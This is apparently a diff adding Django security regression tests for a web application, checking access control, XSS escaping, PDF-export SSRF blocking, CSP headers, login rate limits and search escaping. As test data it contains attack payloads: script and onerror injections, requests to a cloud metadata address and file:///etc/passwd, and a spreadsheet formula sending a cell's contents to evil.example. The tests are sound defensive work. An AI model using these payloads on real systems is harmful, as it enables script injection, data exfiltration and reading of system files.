@@ -1,0 +1,418 @@
+from django.test import RequestFactory
+from django.urls import reverse
+
+from insitu.tests import base
+from insitu.views.protected import AllowAny, ProtectedView
+
+XSS = '<img src=x onerror="alert(1)">'
+XSS_ESCAPED = "&lt;img src=x onerror=&quot;alert(1)&quot;&gt;"
+
+
+class ProtectedViewDefaultTest(base.FormCheckTestCase):
+    """A view that forgets its permission_classes is not public."""
+
+    class NoPermissions(ProtectedView):
+        def get(self, request):
+            from django.http import HttpResponse
+
+            return HttpResponse("secret")
+
+    class Public(ProtectedView):
+        permission_classes = (AllowAny,)
+
+        def get(self, request):
+            from django.http import HttpResponse
+
+            return HttpResponse("public")
+
+    def test_no_permission_classes_denies(self):
+        request = RequestFactory().get("/")
+        request.user = self.creator
+        with self.assertLogs("insitu.views.protected.views", "ERROR"):
+            resp = self.NoPermissions.as_view()(request)
+        self.assertEqual(resp.status_code, 403)
+
+    def test_allow_any(self):
+        from django.contrib.auth.models import AnonymousUser
+
+        request = RequestFactory().get("/")
+        request.user = AnonymousUser()
+        resp = self.Public.as_view()(request)
+        self.assertEqual(resp.status_code, 200)
+
+
+class ExportLogsTest(base.FormCheckTestCase):
+    def setUp(self):
+        super().setUp()
+        self.url = reverse("export_logs")
+        self.params = {
+            "start_date": "2000-01-01",
+            "end_date": "2100-01-01",
+            "requested_user": self.creator.username,
+        }
+
+    def test_anonymous_forbidden(self):
+        resp = self.client.get(self.url, self.params)
+        self.assertNotEqual(resp.status_code, 200)
+        self.assertNotIn("spreadsheet", resp.get("Content-Type", ""))
+
+    def test_logged_in(self):
+        self.client.force_login(self.creator)
+        resp = self.client.get(self.url, self.params)
+        self.assertEqual(resp.status_code, 200)
+
+    def test_missing_and_invalid_dates(self):
+        self.client.force_login(self.creator)
+        resp = self.client.get(self.url, {"requested_user": self.creator.username})
+        self.assertEqual(resp.status_code, 200)
+        resp = self.client.get(self.url, {"start_date": "not-a-date"})
+        self.assertEqual(resp.status_code, 400)
+
+    def test_change_name_email_anonymous(self):
+        resp = self.client.post(reverse("change_name_email"), {"first_name": "x"})
+        self.assertNotEqual(resp.status_code, 302)
+
+
+class ListJsonEscapingTest(base.FormCheckTestCase):
+    """DataTables inserts the cells as HTML: user-entered values are escaped,
+    the links to the detail pages are kept."""
+
+    def test_product_name_escaped(self):
+        product = base.ProductFactory(name=XSS, acronym=XSS)
+        data = self.client.get(reverse("product:json")).json()
+        row = next(r for r in data["data"] if str(r[0]) == str(product.pk))
+        cells = " ".join(str(c) for c in row)
+        self.assertNotIn("<img", cells)
+        self.assertIn(XSS_ESCAPED, cells)
+        url = reverse("product:detail", kwargs={"pk": product.pk})
+        self.assertIn(f'<a href="{url}">', cells)
+
+    def test_provider_cells_escaped(self):
+        provider = base.DataProviderFactory(
+            name=XSS, native_name=XSS, created_by=self.creator
+        )
+        base.DataProviderDetailsFactory(
+            data_provider=provider, email=XSS, phone=XSS, created_by=self.creator
+        )
+        data = self.client.get(reverse("provider:json")).json()
+        row = next(r for r in data["data"] if str(r[0]) == str(provider.pk))
+        cells = " ".join(str(c) for c in row)
+        self.assertNotIn("<img", cells)
+        self.assertIn(XSS_ESCAPED, cells)
+        url = reverse("provider:detail", kwargs={"pk": provider.pk})
+        self.assertIn(f"<a href='{url}'>", cells)
+        # booleans stay booleans (the JS renders them as icons)
+        self.assertTrue(any(isinstance(c, bool) for c in row), row)
+
+
+class MarkdownxStaffOnlyTest(base.FormCheckTestCase):
+    def test_anonymous_and_non_staff(self):
+        for user in (None, self.creator):
+            if user:
+                self.client.force_login(user)
+            for name in ("markdownx_upload", "markdownx_markdownify"):
+                resp = self.client.post(reverse(name), {"content": "# x"})
+                self.assertEqual(resp.status_code, 302, name)  # to the admin login
+
+    def test_staff(self):
+        self.client.force_login(base.UserFactory(username="Staff", is_staff=True))
+        resp = self.client.post(reverse("markdownx_markdownify"), {"content": "# x"})
+        self.assertEqual(resp.status_code, 200)
+        self.assertIn(b"<h1>x</h1>", resp.content)
+
+
+class PivotPDFTest(base.FormCheckTestCase):
+    url = "/reports/report/pdf/"
+    table = "<table class='pvtTable'><tr><th>Name</th></tr><tr><td>1</td></tr></table>"
+
+    def test_anonymous_can_export(self):
+        resp = self.client.post(self.url, {"data": self.table, "title": "T"})
+        self.assertEqual(resp.status_code, 200)
+        self.assertEqual(resp["Content-Type"], "application/pdf")
+        self.assertTrue(resp.content.startswith(b"%PDF"))
+
+    def test_no_network_or_file_access(self):
+        import socket
+        from unittest.mock import patch
+
+        html = (
+            self.table
+            + '<img src="http://169.254.169.254/latest/meta-data/">'
+            + '<img src="http://example.com/x.png">'
+            + '<img src="file:///etc/passwd">'
+            + '<link rel="stylesheet" href="http://elasticsearch:9200/_cat/indices">'
+        )
+        with patch.object(
+            socket, "create_connection", side_effect=AssertionError("network")
+        ) as conn, patch.object(
+            socket, "getaddrinfo", side_effect=AssertionError("dns")
+        ) as dns:
+            resp = self.client.post(self.url, {"data": html})
+        conn.assert_not_called()
+        dns.assert_not_called()
+        self.assertNotIn(b"root:", resp.content)
+
+    def test_error_does_not_echo_html(self):
+        from unittest.mock import patch
+
+        with patch("insitu.views.reports.pisa.CreatePDF", side_effect=ValueError):
+            resp = self.client.post(self.url, {"data": "<script>x</script>"})
+        self.assertEqual(resp.status_code, 400)
+        self.assertNotIn(b"<script>", resp.content)
+
+
+class ContentSecurityPolicyTest(base.FormCheckTestCase):
+    def test_header(self):
+        resp = self.client.get(reverse("about"))
+        policy = resp["Content-Security-Policy"]
+        directives = dict(
+            (d.strip().split(" ", 1) + [""])[:2]
+            for d in policy.split(";")
+            if d.strip()
+        )
+        script_src = directives["script-src"]
+        self.assertIn("'nonce-", script_src)
+        self.assertNotIn("'unsafe-inline'", script_src)
+        self.assertNotIn("'unsafe-eval'", script_src)
+        self.assertEqual(directives["object-src"], "'none'")
+        self.assertEqual(directives["default-src"], "'self'")
+        # the inline scripts of the page carry this request's nonce
+        nonce = script_src.split("'nonce-")[1].split("'")[0]
+        self.assertIn(f'nonce="{nonce}"', resp.content.decode())
+
+
+class LoginRateLimitTest(base.FormCheckTestCase):
+    def setUp(self):
+        super().setUp()
+        from django.core.cache import caches
+
+        caches["ratelimit"].clear()
+        self.user = base.UserFactory(username="limited")
+        self.user.set_password("right-password")
+        self.user.save()
+
+    def login(self, password):
+        return self.client.post(
+            reverse("auth:login"), {"username": "limited", "password": password}
+        )
+
+    def test_locked_after_failures(self):
+        from django.test import override_settings
+
+        with override_settings(LOGIN_FAILURES_LIMIT=3):
+            for _ in range(3):
+                self.assertEqual(self.login("wrong").status_code, 200)
+            resp = self.login("right-password")
+        self.assertEqual(resp.status_code, 200)  # the form again, not logged in
+        self.assertContains(resp, "Too many failed login attempts")
+        self.assertNotIn("_auth_user_id", self.client.session)
+
+    def test_success_resets_counter(self):
+        from django.test import override_settings
+
+        with override_settings(LOGIN_FAILURES_LIMIT=3):
+            self.login("wrong")
+            self.login("wrong")
+            self.assertEqual(self.login("right-password").status_code, 302)
+            self.client.logout()
+            self.login("wrong")
+            self.login("wrong")
+            self.assertEqual(self.login("right-password").status_code, 302)
+
+
+class PasswordResetRateLimitTest(base.FormCheckTestCase):
+    def test_emails_limited(self):
+        from django.core import mail
+        from django.core.cache import caches
+        from django.test import override_settings
+
+        caches["ratelimit"].clear()
+        base.UserFactory(username="resetme", email="reset@example.com")
+        with override_settings(PASSWORD_RESET_REQUESTS_LIMIT=2):
+            for _ in range(4):
+                resp = self.client.post(
+                    reverse("password_reset"), {"email": "reset@example.com"}
+                )
+                self.assertEqual(resp.status_code, 302)  # same answer every time
+        self.assertEqual(len(mail.outbox), 2)
+
+
+class ApiTokenTest(base.FormCheckTestCase):
+    url = "/provider/list/json/"
+
+    def get(self, token):
+        return self.client.get(self.url, HTTP_AUTHORIZATION=f"Token {token}")
+
+    def test_token(self):
+        from unittest.mock import patch
+
+        with patch("insitu.views.protected.permissions.API_TOKEN", "s3cret"):
+            self.assertEqual(self.get("s3cret").status_code, 200)
+            self.assertNotEqual(self.get("wrong").status_code, 200)
+            self.assertNotEqual(self.get("").status_code, 200)
+
+    def test_closed_without_configured_token(self):
+        from unittest.mock import patch
+
+        with patch("insitu.views.protected.permissions.API_TOKEN", ""):
+            self.assertNotEqual(self.get("").status_code, 200)
+
+
+class SettingsTest(base.FormCheckTestCase):
+    def run_settings(self, env):
+        import os
+        import subprocess
+        import sys
+
+        code = "import copernicus.settings as s; print(s.SESSION_COOKIE_SECURE)"
+        clean = {
+            k: v for k, v in os.environ.items() if k not in ("SECRET_KEY", "DEBUG")
+        }
+        return subprocess.run(
+            [sys.executable, "-c", code],
+            env={**clean, "ALLOWED_HOSTS": "localhost", **env},
+            capture_output=True,
+            text=True,
+        )
+
+    def test_secret_key_required_without_debug(self):
+        result = self.run_settings({})
+        self.assertNotEqual(result.returncode, 0)
+        self.assertIn("SECRET_KEY must be set", result.stderr)
+
+    def test_secure_cookies_by_default(self):
+        result = self.run_settings({"SECRET_KEY": "x"})
+        self.assertEqual(result.stdout.strip(), "True", result.stderr)
+
+    def test_debug_without_secret_key(self):
+        result = self.run_settings({"DEBUG": "1"})
+        self.assertEqual(result.stdout.strip(), "False", result.stderr)
+
+
+class SearchEscapingTest(base.FormCheckTestCase):
+    def test_escape_phrase(self):
+        from insitu.views.base import escape_phrase
+
+        self.assertEqual(escape_phrase('a" OR name:/.*/'), 'a\\" OR name:/.*/')
+        self.assertEqual(escape_phrase("a\\"), "a\\\\")
+
+    def test_query_syntax_is_not_applied(self):
+        base.ProductFactory(name="Test product")
+        base.ProductFactory(name="Other product")
+        # a regular expression matching everything, outside the phrase
+        resp = self.client.get(
+            reverse("product:json"), {"search[value]": 'zzz" OR name:/.*/ OR "'}
+        )
+        self.assertEqual(resp.status_code, 200)
+        self.assertEqual(resp.json()["recordsFiltered"], 0)
+
+
+class ExcelFormulaTest(base.FormCheckTestCase):
+    FORMULA = '=HYPERLINK("https://evil.example/?"&A1,"x")'
+
+    def assert_text_cells(self, content):
+        from io import BytesIO
+
+        from openpyxl import load_workbook
+
+        wb = load_workbook(BytesIO(content))
+        cells = [c for ws in wb for row in ws.iter_rows() for c in row]
+        found = [c for c in cells if c.value == self.FORMULA]
+        self.assertTrue(found, "the value is missing from the file")
+        for cell in found:
+            self.assertEqual(cell.data_type, "s")
+
+    def test_explorer_exporter(self):
+        from explorer.models import Query
+
+        query = Query.objects.create(
+            title="F",
+            sql=f"SELECT '{self.FORMULA.replace(chr(39), chr(39) * 2)}' AS v",
+        )
+        self.client.force_login(self.creator)
+        resp = self.client.get(
+            reverse("reports:download", kwargs={"query_id": query.pk}),
+            {"format": "excel"},
+        )
+        self.assertEqual(resp.status_code, 200)
+        self.assert_text_cells(resp.content)
+
+    def test_logs_export(self):
+        from insitu.models import LoggedAction
+
+        from django.utils import timezone
+
+        LoggedAction.objects.create(
+            logged_date=timezone.now(),
+            user=self.creator.username,
+            action="x",
+            target_type="x",
+            target_note=self.FORMULA,
+        )
+        self.client.force_login(self.creator)
+        resp = self.client.get(
+            reverse("export_logs"),
+            {
+                "start_date": "2000-01-01",
+                "end_date": "2100-01-01",
+                "requested_user": self.creator.username,
+            },
+        )
+        self.assert_text_cells(resp.content)
+
+    def test_products_export(self):
+        base.ProductFactory(name=self.FORMULA)
+        self.client.force_login(base.UserFactory(username="su", is_superuser=True))
+        resp = self.client.get(reverse("product:export"))
+        self.assertEqual(resp.status_code, 200)
+        self.assert_text_cells(resp.content)
+
+
+class AboutPageSanitizingTest(base.FormCheckTestCase):
+    def test_release_and_changelog(self):
+        from insitu.models import ChangeLog, Release
+
+        Release.objects.create(
+            version="1",
+            current=True,
+            description='# Title\n\n<script>alert(1)</script><img src=x onerror="alert(2)">',
+        )
+        ChangeLog.objects.create(
+            version="1",
+            current=True,
+            description='<b>bold</b><script>alert(3)</script><a href="javascript:alert(4)">x</a>',
+        )
+        self.client.force_login(self.creator)  # the changelog is for users
+        html = self.client.get(reverse("about")).content.decode()
+        self.assertIn("<h1>Title</h1>", html)
+        self.assertIn("<b>bold</b>", html)
+        for bad in ("alert(1)", "onerror", "alert(3)", "javascript:"):
+            self.assertNotIn(bad, html)
+
+
+class LogoutAndDocsTest(base.FormCheckTestCase):
+    def test_nav_logs_out_with_post(self):
+        self.client.force_login(self.creator)
+        html = self.client.get(reverse("about")).content.decode()
+        self.assertIn(f'<form method="POST" action="{reverse("auth:logout")}"', html)
+        self.assertNotIn(f'<a href="{reverse("auth:logout")}"', html)
+
+    def test_user_guide_is_public(self):
+        resp = self.client.get(reverse("user_manual"))
+        self.assertEqual(resp.status_code, 200)
+
+
+class SentryUserTest(base.FormCheckTestCase):
+    def test_no_email(self):
+        from unittest.mock import patch
+
+        from django.test import override_settings
+
+        self.client.force_login(self.creator)
+        with override_settings(SENTRY_DSN="https://k@sentry.example/1"), patch(
+            "insitu.middleware.sentry_sdk.set_user"
+        ) as set_user:
+            self.client.get(reverse("about"))
+        set_user.assert_called_once_with(
+            {"id": self.creator.id, "username": self.creator.username}
+        )
